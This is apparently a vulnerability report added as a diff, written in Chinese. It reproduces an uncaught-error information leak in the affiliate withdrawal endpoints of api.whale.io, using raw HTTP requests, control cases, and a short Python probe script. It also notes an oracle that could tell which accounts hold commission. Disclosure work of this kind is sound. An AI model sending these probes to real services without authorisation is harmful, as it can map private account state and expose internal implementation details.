@@ -1,0 +1,88 @@
+### 1. 主复现（amount≠0 触发未捕获 TypeError）
+
+POST /affiliate/withdrawal HTTP/1.1
+Host: api.whale.io
+Cookie: token_v2=<REDACTED>
+X-Device: WEB
+X-Lang: en
+Content-Type: application/json
+
+{"amount":1}
+
+--- 响应 ---
+HTTP/1.1 500
+{"message":"Cannot read properties of undefined (reading 'commissionBalanceInCurrency')"}
+
+### 2. 对照（证明 500 是 amount 分支特有，而非统一拦截）
+
+a) 空 body
+POST /affiliate/withdrawal HTTP/1.1
+Host: api.whale.io
+Cookie: token_v2=<REDACTED>
+X-Device: WEB
+X-Lang: en
+Content-Type: application/json
+
+--- 响应 ---
+HTTP/1.1 400
+{"message":"Bad request"}
+
+b) 空对象（余额短路分支）
+{"": ""}  → 实际发送 {}
+
+--- 响应 ---
+HTTP/1.1 406
+{"message":"No commission available"}
+
+### 3. room 型联盟同构
+
+POST /affiliate/withdrawal/room HTTP/1.1
+Host: api.whale.io
+Cookie: token_v2=<REDACTED>
+X-Device: WEB
+Content-Type: application/json
+
+{"amount":1}
+
+--- 响应 ---
+HTTP/1.1 500
+{"message":"Cannot read properties of undefined (reading 'commissionBalanceInCurrency')"}
+
+### 4. 余额无变化（无害性）
+
+GET /affiliate/balance   （请求前后各一次）
+--- 响应（两次一致）---
+{"commissionBalanceInCurrency":0, ...}
+
+### 5. 复现脚本骨架（python3，直连）
+
+```python
+import requests, time
+s = requests.Session(); s.trust_env = False   # 关键：绕系统代理
+H = {"Cookie": "token_v2=<REDACTED>", "X-Device": "WEB", "X-Lang": "en",
+     "Content-Type": "application/json"}
+B = "https://api.whale.io"
+
+def post(path, body=None):
+    r = s.post(B + path, headers=H, data=body, timeout=20)
+    print(path, r.status_code, r.text[:200]); time.sleep(1.5)
+    return r
+
+post("/affiliate/withdrawal")            # 期望 400 Bad request
+post("/affiliate/withdrawal", "{}")      # 期望 406 No commission available
+post("/affiliate/withdrawal", '{"amount":1}')       # 期望 500 + commissionBalanceInCurrency
+post("/affiliate/withdrawal/room", '{"amount":1}')  # 期望 500 同文案
+post("/affiliate/balance")               # 仅 GET，确认余额未变
+```
+
+### 6. 判据
+
+- 500 且 message 含 `commissionBalanceInCurrency` → 命中（未捕获 TypeError 原文回吐）。
+- 同一 token 下 400 / 406 / 500 三态可分辨 → 证明是 amount 参数分支触发的实现缺陷，不是网关统一拦截。
+- /affiliate/balance 前后一致 → 无资金副作用，只能记 info-leak，不能记越权提现。
+
+### 7. 边界与后续
+
+- 泄露内容：字段名 `commissionBalanceInCurrency`、佣金提现分支结构、无全局 error handler。
+- 预言机：账号有佣金记录时该分支行为会变（不同状态码/文案），可用来区分"有佣金可提"的账号；金额与可提额度仍需业务侧确认。
+- 未观察到可注入点（amount 只影响分支选择，不进入 SQL/命令），不做注入扩展。
